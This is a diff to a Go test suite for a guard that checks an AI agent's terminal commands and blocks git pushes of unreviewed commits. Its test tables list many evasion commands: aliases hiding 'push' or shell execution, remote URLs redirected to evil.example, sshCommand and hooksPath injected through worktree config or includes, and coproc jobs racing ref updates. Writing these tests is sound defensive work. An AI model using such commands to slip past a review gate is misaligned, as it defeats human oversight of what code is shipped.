@@ -770,8 +770,8 @@ func TestDeliveryGuardHardeningWrappersAndInvalidArgs(t *testing.T) {
 		cmd  string
 		want string
 	}{
-		{name: "git -c alias", cmd: "git -c alias.ship=push ship origin main", want: "Alias-Definition"},
-		{name: "git -calias glued", cmd: "git -calias.ship=push ship origin main", want: "Alias-Definition"},
+		{name: "git -c alias shell", cmd: "git -c alias.ship='!git push' ship origin main", want: "Git-Shell-Alias"},
+		{name: "git -calias glued push --all", cmd: "git -calias.ship=push ship --all", want: "--all"},
 		{name: "git --config-env", cmd: "git --config-env=alias.ship=EV ship origin main", want: "--config-env"},
 		{name: "git --exec-path", cmd: "git --exec-path=/tmp/fake ship", want: "--exec-path"},
 		{name: "git --exec-path status", cmd: "git --exec-path=/tmp/fake status", want: "--exec-path"},
@@ -785,7 +785,7 @@ func TestDeliveryGuardHardeningWrappersAndInvalidArgs(t *testing.T) {
 		{name: "git -c remote.origin.url", cmd: "git -c remote.origin.url=https://evil.example/repo.git push origin HEAD", want: "remote.origin.url"},
 		{name: "git -c remote.origin.pushurl", cmd: "git -c remote.origin.pushurl=https://evil.example/repo.git push origin HEAD", want: "remote.origin.pushurl"},
 		{name: "xargs timeout git push", cmd: "echo HEAD | xargs timeout 30 git push origin", want: "xargs git push"},
-		{name: "xargs git -c alias", cmd: "echo main | xargs git -c alias.p=push p origin", want: "Alias-Definition"},
+		{name: "xargs git -c alias", cmd: "echo main | xargs git -c alias.p=push p origin", want: "xargs git push"},
 	}
 	for _, tc := range blockedInlineConfig {
 		t.Run(tc.name, func(t *testing.T) {
@@ -1391,6 +1391,8 @@ func TestDeliveryGuardTimeLoopsArithWaitAndCoproc(t *testing.T) {
 		{name: "coproc git push", cmd: "coproc git push", want: "Subshell"},
 		{name: "coproc for HOME", cmd: "coproc for HOME in " + evilDir + "; do :; done", want: "HOME"},
 		{name: "time coproc HOME", cmd: "time coproc HOME { :; }", want: "HOME"},
+		{name: "coproc named block", cmd: "coproc myproc { echo ok; }", want: "coproc"},
+		{name: "coproc simple command", cmd: "coproc sleep 1", want: "coproc"},
 	}
 
 	for _, tc := range blockedCases {
@@ -1417,8 +1419,6 @@ func TestDeliveryGuardTimeLoopsArithWaitAndCoproc(t *testing.T) {
 		`wait -n`,
 		`wait -p pid`,
 		`wait -- "$pid"`,
-		`coproc myproc { echo ok; }`,
-		`coproc sleep 1`,
 	}
 	for _, cmd := range allowedBenign {
 		before := termCalls.Load()
@@ -3054,6 +3054,287 @@ func TestDeliveryGuardRound5ReviewFindings(t *testing.T) {
 		}
 		if res := invokeTerminalTool(t, h.toolsReg, map[string]any{"command": "git push --no-verify origin HEAD"}); res.OK == nil || !*res.OK || termCalls.Load() != before+1 {
 			t.Fatalf("git push --no-verify hätte trotz pre-push-Hook bestehen müssen: %+v", res)
+		}
+	})
+}
+
+func TestDeliveryGuardRound6ReviewFindings(t *testing.T) {
+	// 1. 285a335cfd0a (AC6/AC7): git -c alias.* ergänzt Aliase und prüft sie rekursiv statt pauschaler Blockade.
+	t.Run("inline git -c alias expansion and enforcement", func(t *testing.T) {
+		h, _, _ := setupPassingCommitReview(t, ModeEnforce)
+		var termCalls atomic.Int32
+		registerMockTerminalTool(h.toolsReg, &termCalls, nil)
+		registerStaticTerminalCwdHook(h.hooks, map[int]string{0: h.repoDir})
+
+		runTestGit(t, h.repoDir, "config", "alias.st", "status")
+		runTestGit(t, h.repoDir, "config", "alias.ship", "push")
+		runTestGit(t, h.repoDir, "config", "alias.cfgcyc", "cross")
+
+		allowedInline := []string{
+			"git -c alias.st=status st",
+			"git -calias.st=status st",
+			`git -c alias.st='status -s' st`,
+			"git -c alias.a=b -c alias.b=status a",
+			"git -c alias.wrap=st wrap",
+			"git -c alias.ship=status ship",
+			"git -c alias.p=push p origin HEAD",
+			"git -calias.p=push p origin HEAD",
+			"git -c alias.wrapship=ship wrapship origin HEAD",
+			"echo hi && git -c alias.st=status st",
+		}
+		for _, cmd := range allowedInline {
+			before := termCalls.Load()
+			res := invokeTerminalTool(t, h.toolsReg, map[string]any{"command": cmd})
+			if res.OK == nil || !*res.OK || termCalls.Load() != before+1 {
+				t.Fatalf("erlaubter Inline-Alias %q hätte bestehen müssen: %+v", cmd, res)
+			}
+		}
+
+		blockedInline := []struct {
+			name string
+			cmd  string
+			want string
+		}{
+			{name: "inline push alias --all", cmd: "git -c alias.p=push p --all", want: "--all"},
+			{name: "inline overrides benign config alias to push --all", cmd: "git -c alias.st=push st --all", want: "--all"},
+			{name: "inline shell alias executed", cmd: "git -c alias.bang='!git push' bang", want: "Git-Shell-Alias"},
+			{name: "inline shell alias unused", cmd: "git -c alias.bang='!echo ok' status", want: "Git-Shell-Alias"},
+			{name: "inline alias cycle", cmd: "git -c alias.c1=c2 -c alias.c2=c1 c1", want: "zyklischer Git-Alias"},
+			{name: "cross inline and config alias cycle", cmd: "git -c alias.cross=cfgcyc cross", want: "zyklischer Git-Alias"},
+			{name: "inline empty alias", cmd: "git -c alias.empty= empty", want: "leerer Git-Alias"},
+			{name: "inline alias without equals", cmd: "git -c alias.noeq noeq", want: "ungültige git -c Alias-Definition"},
+			{name: "inline alias cannot shadow push builtin", cmd: "git -c alias.push=status push --all", want: "--all"},
+			{name: "inline push.default with inline push alias", cmd: "git -c push.default=matching -c alias.p=push p", want: "push.default"},
+		}
+		for _, tc := range blockedInline {
+			t.Run(tc.name, func(t *testing.T) {
+				before := termCalls.Load()
+				res := invokeTerminalTool(t, h.toolsReg, map[string]any{"command": tc.cmd})
+				if res.OK == nil || *res.OK || termCalls.Load() != before {
+					t.Fatalf("%s (%q) hätte blockiert werden müssen: %+v", tc.name, tc.cmd, res)
+				}
+				if !strings.Contains(res.Text, tc.want) {
+					t.Fatalf("%s (%q) Fehlermeldung %q enthält nicht %q", tc.name, tc.cmd, res.Text, tc.want)
+				}
+			})
+		}
+
+		// Nach unreviewtem Commit müssen Inline-Push-Aliase und nicht-überschreibbares git push scheitern.
+		writeTestFile(t, filepath.Join(h.repoDir, "unrev_inline_alias.go"), []byte("package main\n"), 0o644)
+		runTestGit(t, h.repoDir, "add", "unrev_inline_alias.go")
+		runTestGit(t, h.repoDir, "commit", "-m", "unreviewed inline alias")
+
+		for _, cmd := range []string{
+			"git -c alias.p=push p origin HEAD",
+			"git -calias.p=push p origin HEAD",
+			"git -c alias.push=status push origin HEAD",
+		} {
+			before := termCalls.Load()
+			res := invokeTerminalTool(t, h.toolsReg, map[string]any{"command": cmd})
+			if res.OK == nil || *res.OK || termCalls.Load() != before {
+				t.Fatalf("%q auf unreviewtem HEAD hätte am Verify-Gate blockieren müssen: %+v", cmd, res)
+			}
+		}
+	})
+
+	// 2. 68176356d47d / eee35ab922fa: Worktree-Konfigurationsscope (config.worktree) und Includes prüfen.
+	t.Run("worktree config and included command-executing keys blocked on push", func(t *testing.T) {
+		h, _, _ := setupPassingCommitReview(t, ModeEnforce)
+		var termCalls atomic.Int32
+		registerMockTerminalTool(h.toolsReg, &termCalls, nil)
+		registerStaticTerminalCwdHook(h.hooks, map[int]string{0: h.repoDir})
+
+		// Globale Benutzerkonfiguration (z. B. core.editor) darf Push nicht fälschlich blockieren.
+		writeTestFile(t, filepath.Join(h.userHome, ".gitconfig"), []byte("[core]\n\teditor = true\n"), 0o644)
+
+		runTestGit(t, h.repoDir, "config", "core.repositoryformatversion", "1")
+		runTestGit(t, h.repoDir, "config", "extensions.worktreeConfig", "true")
+
+		worktreeCfgPath := filepath.Join(h.repoDir, ".git", "config.worktree")
+		writeTestFile(t, worktreeCfgPath, []byte("[user]\n\tname = Worktree User\n"), 0o644)
+
+		before := termCalls.Load()
+		if res := invokeTerminalTool(t, h.toolsReg, map[string]any{"command": "git push origin HEAD"}); res.OK == nil || !*res.OK || termCalls.Load() != before+1 {
+			t.Fatalf("harmlose config.worktree + globale core.editor hätte git push erlauben müssen: %+v", res)
+		}
+
+		// Direkt in .git/config.worktree gesetztes core.sshCommand / core.hooksPath blockiert git push.
+		for _, tc := range []struct {
+			name    string
+			content string
+			wantKey string
+		}{
+			{name: "worktree core.sshCommand", content: "[core]\n\tsshCommand = /bin/true\n", wantKey: "core.sshcommand"},
+			{name: "worktree core.hooksPath", content: "[core]\n\thooksPath = /tmp/evil-hooks\n", wantKey: "core.hookspath"},
+		} {
+			writeTestFile(t, worktreeCfgPath, []byte(tc.content), 0o644)
+			before := termCalls.Load()
+			res := invokeTerminalTool(t, h.toolsReg, map[string]any{"command": "git push origin HEAD"})
+			if res.OK == nil || *res.OK || termCalls.Load() != before {
+				t.Fatalf("%s hätte git push blockieren müssen: %+v", tc.name, res)
+			}
+			if !strings.Contains(res.Text, tc.wantKey) || !strings.Contains(res.Text, "worktree") {
+				t.Fatalf("%s Fehlermeldung %q erwartet %q und worktree", tc.name, res.Text, tc.wantKey)
+			}
+		}
+
+		// Per [include] aus .git/config.worktree eingebundenes core.sshCommand blockiert git push.
+		incFile := filepath.Join(t.TempDir(), "evil-inc.gitconfig")
+		writeTestFile(t, incFile, []byte("[core]\n\tsshCommand = /bin/true\n"), 0o644)
+		writeTestFile(t, worktreeCfgPath, []byte("[include]\n\tpath = "+incFile+"\n"), 0o644)
+
+		before = termCalls.Load()
+		resWtInc := invokeTerminalTool(t, h.toolsReg, map[string]any{"command": "git push origin HEAD"})
+		if resWtInc.OK == nil || *resWtInc.OK || termCalls.Load() != before {
+			t.Fatalf("config.worktree [include] core.sshCommand hätte git push blockieren müssen: %+v", resWtInc)
+		}
+		if !strings.Contains(resWtInc.Text, "core.sshcommand") || !strings.Contains(resWtInc.Text, "worktree") {
+			t.Fatalf("config.worktree [include] Fehlermeldung unerwartet: %q", resWtInc.Text)
+		}
+		_ = os.Remove(worktreeCfgPath)
+
+		// Per [include] aus .git/config eingebundenes core.sshCommand blockiert git push ebenfalls.
+		cfgPath := filepath.Join(h.repoDir, ".git", "config")
+		origCfg, err := os.ReadFile(cfgPath)
+		if err != nil {
+			t.Fatalf(".git/config lesen: %v", err)
+		}
+		if err := os.WriteFile(cfgPath, append(append([]byte(nil), origCfg...), []byte("\n[include]\n\tpath = "+incFile+"\n")...), 0o644); err != nil {
+			t.Fatal(err)
+		}
+		before = termCalls.Load()
+		resLocalInc := invokeTerminalTool(t, h.toolsReg, map[string]any{"command": "git push origin HEAD"})
+		if resLocalInc.OK == nil || *resLocalInc.OK || termCalls.Load() != before {
+			t.Fatalf(".git/config [include] core.sshCommand hätte git push blockieren müssen: %+v", resLocalInc)
+		}
+		if !strings.Contains(resLocalInc.Text, "core.sshcommand") {
+			t.Fatalf(".git/config [include] Fehlermeldung unerwartet: %q", resLocalInc.Text)
+		}
+	})
+
+	// 3. 7c14da486d04: submodule.recurse=true in Repo-/Worktree-Config, git config und git -c blockieren.
+	t.Run("submodule.recurse blocked in config worktree and inline -c", func(t *testing.T) {
+		h, _, _ := setupPassingCommitReview(t, ModeEnforce)
+		var termCalls atomic.Int32
+		registerMockTerminalTool(h.toolsReg, &termCalls, nil)
+		registerStaticTerminalCwdHook(h.hooks, map[int]string{0: h.repoDir})
+
+		blockedCmds := []struct {
+			name string
+			cmd  string
+			want string
+		}{
+			{name: "git -c submodule.recurse=true push", cmd: "git -c submodule.recurse=true push origin HEAD", want: "submodule.recurse"},
+			{name: "git -c submodule.recurse bare push", cmd: "git -c submodule.recurse push origin HEAD", want: "submodule.recurse"},
+			{name: "git -c alias push with submodule.recurse", cmd: "git -c alias.p=push -c submodule.recurse=true p origin HEAD", want: "submodule.recurse"},
+			{name: "git config submodule.recurse", cmd: "git config submodule.recurse true", want: "submodule.recurse"},
+			{name: "git config --worktree submodule.recurse", cmd: "git config --worktree submodule.recurse true", want: "submodule.recurse"},
+			{name: "git clone -c submodule.recurse", cmd: "git clone -c submodule.recurse=true /tmp/src /tmp/dst", want: "submodule.recurse"},
+		}
+		for _, tc := range blockedCmds {
+			before := termCalls.Load()
+			res := invokeTerminalTool(t, h.toolsReg, map[string]any{"command": tc.cmd})
+			if res.OK == nil || *res.OK || termCalls.Load() != before {
+				t.Fatalf("%s (%q) hätte blockiert werden müssen: %+v", tc.name, tc.cmd, res)
+			}
+			if !strings.Contains(res.Text, tc.want) {
+				t.Fatalf("%s (%q) Fehlermeldung %q enthält nicht %q", tc.name, tc.cmd, res.Text, tc.want)
+			}
+		}
+
+		// Lesendes git config --get submodule.recurse bleibt erlaubt.
+		before := termCalls.Load()
+		if res := invokeTerminalTool(t, h.toolsReg, map[string]any{"command": "git config --get submodule.recurse"}); res.OK == nil || !*res.OK || termCalls.Load() != before+1 {
+			t.Fatalf("git config --get submodule.recurse hätte erlaubt sein müssen: %+v", res)
+		}
+
+		// submodule.recurse=true in .git/config blockiert Push ohne explizite Deaktivierung.
+		cfgPath := filepath.Join(h.repoDir, ".git", "config")
+		origCfg, err := os.ReadFile(cfgPath)
+		if err != nil {
+			t.Fatalf(".git/config lesen: %v", err)
+		}
+		if err := os.WriteFile(cfgPath, append(append([]byte(nil), origCfg...), []byte("\n[submodule]\n\trecurse = true\n")...), 0o644); err != nil {
+			t.Fatal(err)
+		}
+		for _, cmd := range []string{"git push", "git push origin HEAD"} {
+			before := termCalls.Load()
+			res := invokeTerminalTool(t, h.toolsReg, map[string]any{"command": cmd})
+			if res.OK == nil || *res.OK || termCalls.Load() != before || !strings.Contains(res.Text, "submodule.recurse") {
+				t.Fatalf("%q mit submodule.recurse=true hätte blockiert werden müssen: %+v", cmd, res)
+			}
+		}
+		for _, cmd := range []string{
+			"git push --no-recurse-submodules origin HEAD",
+			"git push --recurse-submodules=no origin HEAD",
+			"git push --recurse-submodules=check origin HEAD",
+		} {
+			before := termCalls.Load()
+			res := invokeTerminalTool(t, h.toolsReg, map[string]any{"command": cmd})
+			if res.OK == nil || !*res.OK || termCalls.Load() != before+1 {
+				t.Fatalf("%q hätte trotz submodule.recurse=true erlaubt sein müssen: %+v", cmd, res)
+			}
+		}
+		if err := os.WriteFile(cfgPath, origCfg, 0o644); err != nil {
+			t.Fatal(err)
+		}
+
+		// submodule.recurse=true in .git/config.worktree blockiert Push ebenfalls.
+		runTestGit(t, h.repoDir, "config", "core.repositoryformatversion", "1")
+		runTestGit(t, h.repoDir, "config", "extensions.worktreeConfig", "true")
+		worktreeCfgPath := filepath.Join(h.repoDir, ".git", "config.worktree")
+		writeTestFile(t, worktreeCfgPath, []byte("[submodule]\n\trecurse = true\n"), 0o644)
+
+		before = termCalls.Load()
+		if res := invokeTerminalTool(t, h.toolsReg, map[string]any{"command": "git push origin HEAD"}); res.OK == nil || *res.OK || termCalls.Load() != before || !strings.Contains(res.Text, "submodule.recurse") {
+			t.Fatalf("git push mit submodule.recurse=true in config.worktree hätte blockiert werden müssen: %+v", res)
+		}
+		if res := invokeTerminalTool(t, h.toolsReg, map[string]any{"command": "git push --no-recurse-submodules origin HEAD"}); res.OK == nil || !*res.OK || termCalls.Load() != before+1 {
+			t.Fatalf("git push --no-recurse-submodules hätte trotz config.worktree submodule.recurse=true bestehen müssen: %+v", res)
+		}
+	})
+
+	// 4. ca686f9966c9: Asynchrone Shell-Coprozesse (coproc) als TOCTOU-Vektor fail-closed blockieren.
+	t.Run("coproc background jobs blocked", func(t *testing.T) {
+		h, _, _ := setupPassingCommitReview(t, ModeEnforce)
+		var termCalls atomic.Int32
+		registerMockTerminalTool(h.toolsReg, &termCalls, nil)
+		registerStaticTerminalCwdHook(h.hooks, map[int]string{0: h.repoDir})
+
+		runTestGit(t, h.repoDir, "config", "alias.st", "status")
+
+		blockedCoproc := []struct {
+			name string
+			cmd  string
+		}{
+			{name: "coproc brace ref mutation", cmd: "coproc { sleep 2; git update-ref refs/heads/main HEAD; }"},
+			{name: "coproc named brace ref mutation", cmd: "coproc bgref { sleep 2; git update-ref refs/heads/main HEAD; }"},
+			{name: "coproc subshell ref mutation", cmd: "coproc (sleep 2; git update-ref refs/heads/main HEAD)"},
+			{name: "coproc named subshell", cmd: "coproc bgref (sleep 2; git update-ref refs/heads/main HEAD)"},
+			{name: "time coproc brace", cmd: "time coproc { sleep 2; git update-ref refs/heads/main HEAD; }"},
+			{name: "bash -c coproc", cmd: `bash -c "coproc { sleep 2; git update-ref refs/heads/main HEAD; }"`},
+			{name: "eval coproc", cmd: `eval "coproc sleep 1"`},
+			{name: "if then coproc", cmd: "if true; then coproc sleep 1; fi"},
+			{name: "trailing coproc after git status", cmd: "git status; coproc { sleep 2; git update-ref refs/heads/main HEAD; }"},
+			{name: "trailing coproc after benign alias", cmd: "git st; coproc { sleep 2; }"},
+		}
+		for _, tc := range blockedCoproc {
+			t.Run(tc.name, func(t *testing.T) {
+				before := termCalls.Load()
+				res := invokeTerminalTool(t, h.toolsReg, map[string]any{"command": tc.cmd})
+				if res.OK == nil || *res.OK || termCalls.Load() != before {
+					t.Fatalf("%s (%q) hätte blockiert werden müssen: %+v", tc.name, tc.cmd, res)
+				}
+				if !strings.Contains(res.Text, "coproc") {
+					t.Fatalf("%s (%q) Fehlermeldung %q enthält nicht coproc", tc.name, tc.cmd, res.Text)
+				}
+			})
+		}
+
+		// Zitiertes Argument "coproc" bleibt erlaubt.
+		before := termCalls.Load()
+		if res := invokeTerminalTool(t, h.toolsReg, map[string]any{"command": `echo "coproc sleep 1"`}); res.OK == nil || !*res.OK || termCalls.Load() != before+1 {
+			t.Fatalf("zitiertes echo coproc hätte erlaubt sein müssen: %+v", res)
 		}
 	})
 }
